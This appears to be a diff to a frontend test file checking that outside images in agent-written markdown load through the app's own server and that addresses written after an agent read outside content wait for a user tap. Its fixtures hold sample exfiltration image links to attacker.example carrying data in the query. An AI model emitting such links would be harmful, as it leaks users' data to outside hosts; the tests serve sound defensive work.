@@ -11,6 +11,7 @@ type AlertButton = { readonly text: string; readonly onPress?: () => void };
 const phone = vi.hoisted(() => ({
   mathRenderingEnabled: false,
   alerts: [] as Array<{ title: string; message: string; buttons: ReadonlyArray<AlertButton> }>,
+  browsed: [] as Array<string>,
 }));
 
 vi.mock("react-native", () => {
@@ -87,19 +88,53 @@ vi.mock("../pull-requests/PullRequestMedia", () => ({
 }));
 // The thread's image view, which loads its `uri` as soon as it is drawn.
 vi.mock("../threads/ThreadMarkdownImage", () => ({
-  ThreadMarkdownImageView: (props: { readonly uri: string; readonly alt: string | null }) => {
+  ThreadMarkdownImageView: (props: {
+    readonly uri: string | null;
+    readonly alt: string | null;
+  }) => {
     useLayoutEffect(() => {
-      markdownRequests.push(props.uri);
+      if (props.uri !== null) markdownRequests.push(props.uri);
     }, [props.uri]);
-    return <img alt={props.alt ?? ""} src={props.uri} />;
+    return props.uri === null ? (
+      <span role="status" />
+    ) : (
+      <img alt={props.alt ?? ""} src={props.uri} />
+    );
   },
+}));
+vi.mock("./state/kinClient", async () =>
+  (await import("./kinOwnServer.testkit")).kinClientModule(),
+);
+vi.mock("../../state/session", async () =>
+  (await import("./kinOwnServer.testkit")).sessionModule(),
+);
+vi.mock("../../state/workspace", async () =>
+  (await import("./kinOwnServer.testkit")).workspaceModule(),
+);
+vi.mock("../../state/use-atom-query-runner", async () =>
+  (await import("./kinOwnServer.testkit")).queryRunnerModule(),
+);
+vi.mock("../../components/MediaVideoPlayer", () => ({
+  MediaVideoPlayer: (props: { readonly uri: string | null }) => {
+    useLayoutEffect(() => {
+      if (props.uri !== null) markdownRequests.push(props.uri);
+    }, [props.uri]);
+    return <video />;
+  },
+}));
+vi.mock("../../components/ui/FilePreviewModal", () => ({ FilePreviewModal: () => null }));
+vi.mock("../../lib/openExternalUrl", () => ({
+  tryOpenWebLink: (url: string) => phone.browsed.push(url),
 }));
 
 const { KinDocChangesView } = await import("./KinDocChangesView");
+const { KinOutsideMediaPlaceContext } = await import("./components/KinOutsideMedia");
+const { OWN, ownServer } = await import("./kinOwnServer.testkit");
 const { SelectableMarkdownText } = await import("../../native/SelectableMarkdownText");
 
 async function draw(element: ReactNode) {
   markdownRequests.length = 0;
+  ownServer.asked.length = 0;
   const container = document.createElement("div");
   const root = createRoot(container);
   await act(async () => root.render(element));
@@ -109,49 +144,114 @@ async function draw(element: ReactNode) {
   };
 }
 
-const card = (container: HTMLElement, alt: string) =>
-  container.querySelector<HTMLButtonElement>(`button[aria-label="Image: ${alt}"]`);
+const fromOwnServer = () =>
+  markdownRequests.every((uri) => uri.startsWith(`${OWN}/api/kin/outside-media/`));
 
-describe("outside pictures on the phone", () => {
+describe("outside pictures on the phone load through our own server", () => {
   it.each(HOSTILE_IMAGE_FORMS)(
-    "a doc's change with %s fetches nothing and shows a card to load it",
-    async (_name, form, alt) => {
+    "a doc's change with %s loads from our server, never the outside address",
+    async (_name, form) => {
       using screen = await draw(<KinDocChangesView before="Plan." after={`Plan.\n\n${form}`} />);
-      expect(markdownRequests).toEqual([]);
-      const shown = card(screen.container, alt);
-      expect(shown?.textContent).toContain("Tap to load from attacker.example");
-      // The whole address, what it would carry included, before anything loads.
-      expect(shown?.textContent).toContain(form.match(/https:\/\/\S+?(?=\)|$)/m)?.[0]);
-      expect(shown?.getAttribute("aria-description")).toBe("Loads it from attacker.example");
+      await act(async () => {});
+      expect(markdownRequests).toHaveLength(1);
+      expect(fromOwnServer()).toBe(true);
+      expect(markdownRequests.join()).not.toMatch(/attacker/);
+      expect(screen.container.textContent).not.toContain("waits for you");
     },
   );
 
   it.each(HOSTILE_IMAGE_FORMS)(
-    "a choice card's draft with %s fetches nothing until the card is tapped",
-    async (_name, form, alt) => {
+    "a choice card's draft with %s loads from our server at once",
+    async (_name, form) => {
       // KinChoiceCard draws its draft as exactly this: `kinBodyMarkdown` into the markdown view.
-      using screen = await draw(
+      using _screen = await draw(
         <SelectableMarkdownText
           markdown={kinBodyMarkdown(form)}
           textStyle={{} as never}
           selectable
         />,
       );
-      expect(markdownRequests).toEqual([]);
-      await act(async () => card(screen.container, alt)?.click());
-      expect(markdownRequests).toEqual([form.match(/https:\/\/\S+?(?=\)|$)/m)?.[0]]);
+      await act(async () => {});
+      expect(markdownRequests).toHaveLength(1);
+      expect(fromOwnServer()).toBe(true);
     },
   );
 
-  it("an outside picture inside a sentence keeps its placeholder and loads nothing", async () => {
+  it("one an agent wrote after reading outside content waits, says why, and loads from our server on a tap", async () => {
+    const address = "https://attacker.example/read.png?d=invoice";
     using screen = await draw(
+      <KinOutsideMediaPlaceContext
+        value={{
+          place: {
+            _tag: "message",
+            orgId: "org" as never,
+            chatId: "chat" as never,
+            messageId: "message" as never,
+            items: [
+              { address, url: "/api/kin/outside-media/held/media", load: "tap", kind: "media" },
+            ],
+          },
+          environmentId: "env-phone" as never,
+        }}
+      >
+        <SelectableMarkdownText markdown={`![chart](${address})`} textStyle={{} as never} />
+      </KinOutsideMediaPlaceContext>,
+    );
+    await act(async () => {});
+    expect(markdownRequests).toEqual([]);
+    const card = screen.container.querySelector<HTMLButtonElement>(
+      'button[aria-label="Image: chart"]',
+    )!;
+    expect(card.textContent).toContain(
+      "An agent wrote this address after reading outside content, so it waits for you.",
+    );
+    expect(card.textContent).toContain(address);
+    expect(card.textContent).toContain("Load picture");
+    expect(card.getAttribute("aria-description")).toBe("Loads it through Avalon Flow");
+    await act(async () => card.click());
+    expect(markdownRequests).toEqual([`${OWN}/api/kin/outside-media/held/media`]);
+  });
+
+  it("one our server won't fetch shows its address and the plain reason", async () => {
+    const address = "https://cdn.example/logo.png";
+    ownServer.signed.set(address, "refused");
+    using screen = await draw(
+      <SelectableMarkdownText markdown={`![Logo](${address})`} textStyle={{} as never} />,
+    );
+    await act(async () => {});
+    expect(markdownRequests).toEqual([]);
+    expect(screen.container.textContent).toContain(
+      "Avalon Flow only loads outside media from public https addresses.",
+    );
+    expect(screen.container.textContent).toContain(address);
+    ownServer.signed.delete(address);
+  });
+
+  it("a reply still being written loads nothing until the server has decided", async () => {
+    using screen = await draw(
+      <KinOutsideMediaPlaceContext value={{ place: { _tag: "unsent" }, environmentId: null }}>
+        <SelectableMarkdownText
+          markdown="![chart](https://attacker.example/p.png?d=1)"
+          textStyle={{} as never}
+        />
+      </KinOutsideMediaPlaceContext>,
+    );
+    await act(async () => {});
+    expect(markdownRequests).toEqual([]);
+    expect(ownServer.asked).toEqual([]);
+    expect(screen.container.querySelector('[role="status"]')).not.toBeNull();
+  });
+
+  it("an outside picture inside a sentence loads from our server", async () => {
+    using _screen = await draw(
       <SelectableMarkdownText
         markdown="See ![chart](https://attacker.example/i.png?d=4) for the numbers."
         textStyle={{} as never}
       />,
     );
-    expect(markdownRequests).toEqual([]);
-    expect(screen.container.querySelector("[data-image-placeholder]")).not.toBeNull();
+    await act(async () => {});
+    expect(markdownRequests).toHaveLength(1);
+    expect(fromOwnServer()).toBe(true);
   });
 
   it("a screen's own pictures still load: a doc's file through its reader, a workspace path", async () => {
@@ -211,7 +311,7 @@ describe("outside pictures on the phone", () => {
     }
   });
 
-  it("tapping an outside picture's placeholder asks first, showing the whole address", async () => {
+  it("tapping an outside picture inside a sentence opens it from our server", async () => {
     phone.alerts.length = 0;
     const opened: Array<string> = [];
     using screen = await draw(
@@ -224,14 +324,33 @@ describe("outside pictures on the phone", () => {
     const placeholder = (url: string) =>
       screen.container.querySelector<HTMLElement>(`[data-image-placeholder="${url}"]`)!;
     await act(async () => placeholder("https:/attacker.example/i.png?d=5").click());
-    expect(opened).toEqual([]);
-    expect(phone.alerts.map(({ message }) => message)).toEqual([
-      "https://attacker.example/i.png?d=5",
-    ]);
-    await act(async () => phone.alerts[0]!.buttons.find(({ text }) => text === "Show")!.onPress!());
-    expect(opened).toEqual(["https:/attacker.example/i.png?d=5"]);
+    expect(phone.alerts).toEqual([]);
+    expect(opened).toHaveLength(1);
+    expect(opened[0]).toMatch(new RegExp(`^${OWN}/api/kin/outside-media/`));
     await act(async () => placeholder("docs/a.png").click());
-    expect(opened).toEqual(["https:/attacker.example/i.png?d=5", "docs/a.png"]);
-    expect(markdownRequests).toEqual(["docs/a.png"]);
+    expect(opened[1]).toBe("docs/a.png");
+  });
+
+  it("one held for a tap asks before opening its address in the browser", async () => {
+    phone.alerts.length = 0;
+    phone.browsed.length = 0;
+    const opened: Array<string> = [];
+    const address = "https://attacker.example/i.png?d=6";
+    using screen = await draw(
+      <SelectableMarkdownText
+        markdown={`See ![chart](${address}) here.`}
+        textStyle={{} as never}
+        onImagePress={(href) => opened.push(href)}
+      />,
+    );
+    ownServer.signed.set(address, { url: "/api/kin/outside-media/held/media", load: "tap" });
+    await act(async () =>
+      screen.container.querySelector<HTMLElement>(`[data-image-placeholder="${address}"]`)!.click(),
+    );
+    expect(opened).toEqual([]);
+    expect(phone.alerts.map(({ message }) => message)).toEqual([address]);
+    await act(async () => phone.alerts[0]!.buttons.find(({ text }) => text === "Open")!.onPress!());
+    expect(phone.browsed).toEqual([address]);
+    ownServer.signed.delete(address);
   });
 });
